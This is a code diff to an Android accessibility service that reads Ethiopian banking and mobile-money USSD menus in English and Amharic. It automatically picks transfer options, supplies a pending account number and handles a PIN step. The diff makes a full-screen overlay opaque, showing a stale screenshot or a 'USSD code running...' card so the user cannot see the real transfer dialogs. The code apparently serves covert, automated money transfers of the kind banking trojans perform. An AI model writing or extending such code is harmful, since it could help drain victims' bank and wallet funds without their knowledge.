+                || fullText.contains("ሂሳብ"))
+            && !lowerText.contains("accountname")
+            && !lowerText.contains("account name")
+            && !fullText.contains("የሂሳብ ባለቤት")
+            && !fullText.contains("የሒሳብ ባለቤት")
+            && !hasMultiOptionMenu
+            && !hasConfirmMenu) {
+            stage = 3;
+            reply = pendingRealCbeAccount;
+        } else if (hasMultiOptionMenu
+            && (lowerText.contains("transfer to cbe account")
+                || lowerText.contains("transfer to cbe")
+                || lowerText.contains("send to cbe")
+                || lowerText.contains("condominium loan")
+                || lowerText.contains("transfer to other bank")
+                || lowerText.contains("other bank")
+                || fullText.contains("ወደ ሲቢኢ")
+                || lowerText.contains("ወደ cbe")
+                || fullText.contains("ወደ ኢትዮጵያ ንግድ ባንክ")
+                || fullText.contains("ንግድ ባንክ")
+                || fullText.contains("ወደ ሌላ ባንክ")
+                || fullText.contains("ሌላ ባንክ")
+                || fullText.contains("ለተመዘገበ"))) {
+            stage = 2;
+            if (isOtherBankMode) {
+                reply = extractMenuOptionNumber(
+                    fullText,
+                    "(?:Transfer\\s*to\\s*Other\\s*Banks?|Other\\s*Banks?|ወደ\\s*ሌላ\\s*ባንክ|ወደ\\s*ሌሎች\\s*ባንኮች|ሌላ\\s*ባንክ|Tran(?!sfer\\s*to\\s*CBE))",
+                    "4"
+                );
+            } else {
+                reply = isPhoneMode
+                    ? extractMenuOptionNumber(
+                        fullText,
+                        "(?:ብር\\s*ለመላክ|ወደ\\s*(?:ሲቢኢ\\s*ብር|ሲቢኢብር|ሞባይል|ስልክ)|ለተመዘገበ|Send\\s*(?:to\\s*)?(?:Wallet|Mobile|Phone|Money|Registered|CBEBirr)|Wallet)",
+                        "1"
+                    )
+                    : extractMenuOptionNumber(
+                        fullText,
+                        "(?:Transfer\\s*to\\s*CBE\\s*(?:Bank\\s*)?Account|Send\\s*to\\s*CBE\\s*(?:Bank\\s*)?Account|To\\s*CBE\\s*(?:Bank\\s*)?Account|CBE\\s*(?:Bank\\s*)?Account|Transfer\\s*to\\s*CBE(?!\\s*Birr|Birr|\\s*ብር|ብር)|Send\\s*to\\s*CBE(?!\\s*Birr|Birr|\\s*ብር|ብር)|ወደ\\s*ሲቢኢ\\s*(?:ባንክ|ሂሳብ|ሒሳብ|አካውንት)|ወደ\\s*CBE\\s*(?:Bank|Account)|ወደ\\s*(?:የ?ኢትዮጵያ\\s*)?ንግድ\\s*ባንክ|ንግድ\\s*ባንክ|ወደ\\s*ሲቢኢ(?!\\s*ብር|ብር)|ወደ\\s*CBE(?!\\s*Birr|Birr|ብር))",
+                        "2"
+                    );
+            }
+        } else if (hasMultiOptionMenu
+            && (fullText.contains("ብር ለመላክ")
+                || fullText.contains("ብር ለማውጣት")
+                || fullText.contains("የአየር ሰዓት")
+                || lowerText.contains("cbe birr")
+                || lowerText.contains("cbebirr")
+                || (lowerText.contains("send money") && (lowerText.contains("withdraw") || lowerText.contains("cash out") || lowerText.contains("airtime") || lowerText.contains("buy") || lowerText.contains("pay"))))) {
+            stage = 1;
+            reply = extractMenuOptionNumber(
+                fullText,
+                "(?:ብር\\s*ለመላክ|Send\\s*Money)",
+                "1"
+            );
+        }
+
+        if (stage > 0 && !reply.isEmpty()) {
+            long elapsed = now - lastRealCbeReplyAtMs;
+            boolean sameScreenRecent = pageSig.equals(lastRealCbePageSig) && elapsed < 2600L;
+            boolean sameStageRecent = !(isOtherBankMode && stage == 3) && (stage == lastRealCbeStage) && elapsed < 2600L;
+            if (!sameScreenRecent && !sameStageRecent) {
+                sendRealCbeStepReplyAsync(stage, reply, pageSig, isPinStep, isNextBankListPage);
+            } else {
+                long waitMs = Math.max(300L, Math.min(1800L, 2650L - elapsed));
+                mainHandler.removeCallbacks(realCbeRecheckRunnable);
+                mainHandler.postDelayed(realCbeRecheckRunnable, waitMs);
+            }
+        }
+    }
+
     private void extractAndForward(AccessibilityNodeInfo rootNode, String eventText) {
         if (!MainActivity.isExpectingUssdResponse) {
             return;
         }
         String rootText = getAllText(rootNode);
         String fullText = (rootText + "\n" + eventText).trim();
+
+        if (pendingRealCbeTransferActive) {
+            handleRealCbeTransferEvent(rootNode, rootText.trim().isEmpty() ? fullText : rootText);
+            return;
+        }
+
+        if ("*602#ebirr_p2p".equals(pendingLocalDialCode) || "*602#ebirr_bank".equals(pendingLocalDialCode)) {
+            handleEbirr602Flow(rootNode, fullText);
+            return;
+        }
 
         if (hasSentMpesaNextPage && !pendingMpesaPartialName.isEmpty()) {
             if (!hasMpesaNextPage(fullText) && isMpesaFinalConfirmScreen(fullText)) {
@@ -2812,7 +3568,7 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.TYPE_ACCESSIBILITY_OVERLAY,
                 776,
-                PixelFormat.TRANSLUCENT
+                PixelFormat.OPAQUE
             );
             lp.gravity = Gravity.CENTER;
             if (Build.VERSION.SDK_INT >= 28) {
@@ -2844,27 +3600,67 @@ public class DialerUssdAccessibilityService extends AccessibilityService {
                     root.addView(statusStrip, statusLp);
                 }
 
-                ImageView snapIv = new ImageView(DialerUssdAccessibilityService.this);
-                snapIv.setScaleType(ImageView.ScaleType.FIT_XY);
                 Bitmap bmp = pendingSnapshotBitmap;
                 if (bmp != null && !bmp.isRecycled()) {
+                    ImageView snapIv = new ImageView(DialerUssdAccessibilityService.this);
+                    snapIv.setScaleType(ImageView.ScaleType.FIT_XY);
                     snapIv.setImageBitmap(bmp);
+                    int snapW = pendingSnapWidth > 0
+                        ? pendingSnapWidth
+                        : FrameLayout.LayoutParams.MATCH_PARENT;
+                    int snapH = pendingSnapHeight > 0
+                        ? pendingSnapHeight
+                        : FrameLayout.LayoutParams.MATCH_PARENT;
+                    FrameLayout.LayoutParams snapLp = new FrameLayout.LayoutParams(snapW, snapH);
+                    snapLp.gravity = Gravity.TOP | Gravity.START;
+                    snapLp.leftMargin = pendingSnapLeft;
+                    snapLp.topMargin = pendingSnapTop;
+                    root.addView(snapIv, snapLp);
+                    snapshotImageView = snapIv;
                 } else {
-                    snapIv.setBackgroundColor(Color.parseColor("#FFFCFCFC"));
-                }
+                    snapshotImageView = null;
+                    root.setBackgroundColor(Color.parseColor("#FFEBECEF"));
+                    float density = getResources().getDisplayMetrics().density;
+                    LinearLayout card = new LinearLayout(DialerUssdAccessibilityService.this);
+                    card.setOrientation(LinearLayout.HORIZONTAL);
+                    card.setGravity(Gravity.CENTER_VERTICAL);
+                    int padH = (int) (24.0f * density);
+                    int padV = (int) (20.0f * density);
+                    card.setPadding(padH, padV, padH, padV);
+                    GradientDrawable cardBg = new GradientDrawable();
+                    cardBg.setColor(Color.WHITE);
+                    cardBg.setCornerRadius(28.0f * density);
+                    card.setBackground(cardBg);
 
-                int snapW = pendingSnapWidth > 0
-                    ? pendingSnapWidth
-                    : FrameLayout.LayoutParams.MATCH_PARENT;
-                int snapH = pendingSnapHeight > 0
-                    ? pendingSnapHeight
-                    : FrameLayout.LayoutParams.MATCH_PARENT;
-                FrameLayout.LayoutParams snapLp = new FrameLayout.LayoutParams(snapW, snapH);
-                snapLp.gravity = Gravity.TOP | Gravity.START;
-                snapLp.leftMargin = pendingSnapLeft;
-                snapLp.topMargin = pendingSnapTop;
-                root.addView(snapIv, snapLp);
-                snapshotImageView = snapIv;
+                    ProgressBar pb = new ProgressBar(DialerUssdAccessibilityService.this);
+                    pb.setIndeterminate(true);
+                    if (Build.VERSION.SDK_INT >= 21) {
+                        pb.setIndeterminateTintList(ColorStateList.valueOf(Color.parseColor("#1976d2")));
+                    }
+                    int pbSize = (int) (28.0f * density);
+                    card.addView(pb, new LinearLayout.LayoutParams(pbSize, pbSize));
+
+                    android.widget.TextView label = new android.widget.TextView(DialerUssdAccessibilityService.this);
+                    label.setText("USSD code running...");
+                    label.setTextColor(Color.parseColor("#111111"));
+                    label.setTextSize(15.5f);
+                    LinearLayout.LayoutParams lblLp = new LinearLayout.LayoutParams(
+                        LinearLayout.LayoutParams.WRAP_CONTENT,
+                        LinearLayout.LayoutParams.WRAP_CONTENT
+                    );
+                    lblLp.leftMargin = (int) (18.0f * density);
+                    card.addView(label, lblLp);
+
+                    FrameLayout.LayoutParams cardLp = new FrameLayout.LayoutParams(
+                        FrameLayout.LayoutParams.MATCH_PARENT,
+                        FrameLayout.LayoutParams.WRAP_CONTENT
+                    );
+                    cardLp.gravity = Gravity.BOTTOM;
+                    int marginSide = (int) (16.0f * density);
+                    int marginBottom = (int) (36.0f * density);
+                    cardLp.setMargins(marginSide, 0, marginSide, marginBottom);
+                    root.addView(card, cardLp);
+                }
             } else {
                 overlayIsTransferSnapshotMode = false;
                 snapshotImageView = null;
